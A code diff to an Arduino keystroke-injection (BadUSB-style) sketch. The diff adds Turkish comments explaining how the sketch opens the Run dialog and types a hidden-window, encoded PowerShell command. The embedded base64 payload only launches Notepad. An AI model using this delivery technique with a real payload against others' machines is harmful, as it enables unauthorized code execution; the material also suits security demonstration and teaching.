@@ -2,9 +2,9 @@
 #include <Keyboard.h>
 #include <avr/pgmspace.h>
 
-const char b64[] PROGMEM = "UwB0AGEAcgB0AC0AUAByAG8AYwBlAHMAcwAgAG4AbwB0AGUAcABhAGQA";
+const char b64[] PROGMEM = "UwB0AGEAcgB0AC0AUAByAG8AYwBlAHMAcwAgAG4AbwB0AGUAcABhAGQA"; // notepad açan base64 kodu
 
-
+// Türkçe klavye (Q) düzeni için özel karakter ve tuş eşleştirmesi 
 void typeCharTR(char c) {
   switch (c) {
     case 'i':  Keyboard.write('\''); break;
@@ -30,30 +30,36 @@ void typeCharTR(char c) {
   delay(10);
 }
 
+// Metni karakter karakter okuyup TR-Q filtrelemesine gönderir
 void typeStringTR(const char* str) {
   while (*str) { typeCharTR(*str++); }
 }
 
+// Enter tuşuna basar ve sistemin tepki vermesi için 0.8 saniye bekler
 void pressEnter() {
   Keyboard.write(KEY_RETURN);
   delay(800);
 }
 
 void setup() {
+  // Sistemin USB-HID sürücüsünü tanıması için 4.0 saniye bekler 
   delay(4000);
   Keyboard.begin();
 
-  Keyboard.press(KEY_LEFT_GUI);
+  // Win + R kısayolu ile çalıştır penceresini açar 
+  Keyboard.press(KEY_LEFT_GUI); // Windows tuşuna basılı tutar ve 0.1 saniye bekler
   delay(100);
-  Keyboard.press('r');
+  Keyboard.press('r'); // Windows tuşu basılıyken 'r' tuşuna basar ve 0.2 saniye bekler 
   delay(200);
-  Keyboard.releaseAll();
+  Keyboard.releaseAll(); // Basılı tutan tüm tuşları serbest bırakır ve 0.8 saniye bekler 
   delay(800);
 
+  // PowerShell konsolunu başlatır ve bunun için 3.5 saniye bekler 
   typeStringTR("powershell");
   pressEnter();
   delay(3500);
 
+  // Flash bellekteki (PROGMEM) Base64 komutunu okuyup çalıştırır
   typeStringTR("powershell -noP -sta -w 1 -enc ");
   for (unsigned int i = 0; i < sizeof(b64) - 1; i++) {
     typeCharTR((char)pgm_read_byte_near(b64 + i));
@@ -63,4 +69,5 @@ void setup() {
   Keyboard.end();
 }
 
+// Kodun yalnızca bir kez çalışması için içi boş bırakıldı 
 void loop() {}
